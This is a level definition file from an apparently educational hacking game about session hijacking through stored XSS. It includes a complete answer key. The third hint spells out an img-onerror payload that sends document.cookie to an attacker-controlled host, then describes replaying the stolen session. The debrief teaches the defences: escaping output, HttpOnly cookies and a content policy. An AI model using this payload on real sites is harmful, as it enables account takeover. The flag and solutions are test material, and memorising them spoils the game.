@@ -1,0 +1,191 @@
+{
+  "schemaVersion": 1,
+  "id": "borrowed-session",
+  "order": 39,
+  "chapter": 11,
+  "difficulty": "hard",
+  "points": 7400,
+  "title": "Borrowed Session",
+  "summary": "You don't need the password if you can borrow the key.",
+  "briefing": "IT has a new page, **Ask IT**: you write your problem, and somebody in IT reads it. Robin remembers the guest book and has added a **filter** that cuts out `<script>`. \"So now it's safe,\" says Robin. Vera isn't so sure.\n\nThis time the visitor carries something better than a flag. The person who reads your message is **logged in**, and their browser has a **session** cookie. The site knows who you are only by that value. Whoever has it *is* that person.\n\nVera's test account in IT reads everything you send. Get a script past the filter, borrow the session, and use it yourself. The proof is on the page for IT staff, `/admin/`.",
+  "objective": "Take over the IT account's session and open the page for IT staff.",
+  "debrief": "Three steps: a script in a place the filter didn't look, a session cookie sent to your log, and the same value pasted into your own browser. The site then thought you were IT. No password, and a second factor wouldn't have helped either: the login was already done.\n\nThe filter looked for one spelling of one tag. There are hundreds of ways to start a script, so lists of forbidden words always lose. **Escaping** all text when it's shown wins, because then nothing can be anything but text.\n\nAnd sessions are keys. Mark the cookie **HttpOnly** so scripts can't read it, let it run out quickly, and ask for the password again before anything important.\n\nChapter 11 done. Until now you attacked servers. Now you know why the *visitors* need protection too.",
+  "flag": "FLAG{y0ur_s3ss10n_1s_m1n3}",
+  "hints": [
+    "Send `<script>alert(1)</script>` and look at what's left of it: the filter only cuts out what it knows. Is there another tag that can run a script? And once you have a session cookie, where in your own browser does it belong?",
+    "A picture that can't be found runs its `onerror`: `<img src=x onerror=\"…\">`. Put the same kind of `fetch` in there as in the guest book. In `/var/log/nginx/access.log`, look for the line that *isn't* from your own address, 192.0.2.5. Then change your `session` under Cookies.",
+    "At `http://192.0.2.84/ask`, send `<img src=x onerror=\"fetch('http://192.0.2.5/?c=' + document.cookie)\">`. Run `grep 192.0.2.84 /var/log/nginx/access.log` and copy the value after `session=`. In the Browser, tap Cookies, save it as `session`, and open `http://192.0.2.84/admin/`."
+  ],
+  "skills": [
+    "xss",
+    "cookies",
+    "grep"
+  ],
+  "techniques": [
+    "session-hijacking"
+  ],
+  "bookmarks": [
+    {
+      "title": "Ask IT",
+      "url": "http://192.0.2.84/"
+    }
+  ],
+  "mails": [
+    {
+      "trigger": "assigned",
+      "from": "Vera Lind",
+      "role": "Head of Security",
+      "subject": "\"So now it's safe\"",
+      "body": "Hi {player},\n\nRobin has put a filter on the new Ask IT page. It removes `<script>`. I've worked in security for a long time, and \"so now it's safe\" is the sentence I like least.\n\nI've made a test account in IT that opens every message. If you can become that account, a real attacker could become Jonas. Everything you do is on the test page, and nobody's real session is involved.\n\nMission: **Borrowed Session**.\n\nVera"
+    },
+    {
+      "trigger": "solved",
+      "from": "Robin Holm",
+      "role": "Developer",
+      "subject": "Re: \"So now it's safe\"",
+      "body": "Hi {player},\n\nI've read your report. Twice. A PICTURE. That doesn't even EXIST.\n\nThe filter is gone. Everything is escaped where it's shown, the session cookie is HttpOnly, and there's a policy that says which scripts may run at all. Three layers, so that the next time I'm wrong about one, the others are still there.\n\nVera has asked me to stop saying \"so now it's safe\". I'm allowed to say \"safer\".\n\nThanks. Really.\n\nRobin"
+    }
+  ],
+  "fileSystem": {
+    "hostname": "dottech-sec",
+    "files": [
+      {
+        "path": "/home/user/scope.txt",
+        "lines": [
+          "PENETRATION TEST – ASK IT",
+          "",
+          "Goal:        open the page for IT staff, /admin/",
+          "In scope:    the web site on 192.0.2.84",
+          "Test victim: Vera's test account in IT (reads every message)",
+          "Your server: http://192.0.2.5/  –  log: /var/log/nginx/access.log",
+          "Not allowed: guessing passwords, attacking real colleagues",
+          "",
+          "Approved by: Vera Lind and Robin Holm"
+        ]
+      },
+      {
+        "path": "/var/log/nginx/access.log",
+        "owner": "root",
+        "mode": "644",
+        "lines": [
+          "192.0.2.14 - - [13/Mar/2026:16:20:41 +0000] \"GET / HTTP/1.1\" 200"
+        ]
+      }
+    ]
+  },
+  "network": {
+    "address": "192.0.2.5",
+    "hosts": [
+      {
+        "hostname": "ask-it",
+        "address": "192.0.2.84",
+        "services": [
+          {
+            "port": 80,
+            "name": "http",
+            "version": "nginx 1.24.0 (Ubuntu)",
+            "site": {
+              "cookies": {
+                "session": "visitor"
+              },
+              "cookiePages": [
+                {
+                  "path": "/admin",
+                  "cookie": "session",
+                  "value": "9f27c1e84ab05d36",
+                  "denied": "<h1>IT staff only</h1>\n<p>Your session doesn't belong to anyone in IT.</p>\n<p><a href=\"/\">Back to Ask IT</a></p>"
+                }
+              ],
+              "messages": {
+                "path": "/ask",
+                "page": "/srv/ask/page.html",
+                "store": "/srv/ask/messages.html",
+                "removes": [
+                  "<script>",
+                  "</script>"
+                ],
+                "visitor": {
+                  "cookies": {
+                    "session": "9f27c1e84ab05d36"
+                  }
+                }
+              }
+            }
+          }
+        ],
+        "fileSystem": {
+          "files": [
+            {
+              "path": "/var/www/html/index.html",
+              "lines": [
+                "<!DOCTYPE html>",
+                "<html>",
+                "<head>",
+                "  <title>Ask IT</title>",
+                "</head>",
+                "<body>",
+                "  <div class=\"brand\">Ask IT</div>",
+                "  <div class=\"card\">",
+                "    <h1>Ask IT</h1>",
+                "    <p>Something not working? Write to us. We read everything!</p>",
+                "    <p><a href=\"/ask\">Ask a question</a></p>",
+                "    <p class=\"muted\"><a href=\"/admin/\">For IT staff</a></p>",
+                "  </div>",
+                "</body>",
+                "</html>"
+              ]
+            },
+            {
+              "path": "/srv/ask/page.html",
+              "lines": [
+                "<!DOCTYPE html>",
+                "<html>",
+                "<head>",
+                "  <title>Ask IT – questions</title>",
+                "</head>",
+                "<body>",
+                "  <div class=\"brand\">Ask IT <a href=\"/\">Start</a></div>",
+                "  <div class=\"card\">",
+                "    <h1>Your question</h1>",
+                "    <form action=\"/ask\" method=\"post\">",
+                "      <label>What's the problem?</label>",
+                "      <input name=\"message\" placeholder=\"Describe the problem\">",
+                "      <button>Send to IT</button>",
+                "    </form>",
+                "    <h2>Sent to IT</h2>",
+                "    {messages}",
+                "    <p class=\"muted\">Protected by RobinFilter 1.0. Someone in IT reads every message at once.</p>",
+                "  </div>",
+                "</body>",
+                "</html>"
+              ]
+            },
+            {
+              "path": "/var/www/html/admin/index.html",
+              "lines": [
+                "<!DOCTYPE html>",
+                "<html>",
+                "<head>",
+                "  <title>IT staff</title>",
+                "</head>",
+                "<body>",
+                "  <div class=\"brand\">Ask IT <a href=\"/\">Start</a></div>",
+                "  <div class=\"card\">",
+                "    <h1>Welcome, IT!</h1>",
+                "    <table>",
+                "      <tr><th>Open questions</th><td>47</td></tr>",
+                "      <tr><th>About the printer</th><td>41</td></tr>",
+                "    </table>",
+                "    <p>Vera's proof:</p>",
+                "    <p class=\"proof\">FLAG{y0ur_s3ss10n_1s_m1n3}</p>",
+                "  </div>",
+                "</body>",
+                "</html>"
+              ]
+            }
+          ]
+        }
+      }
+    ]
+  }
+}
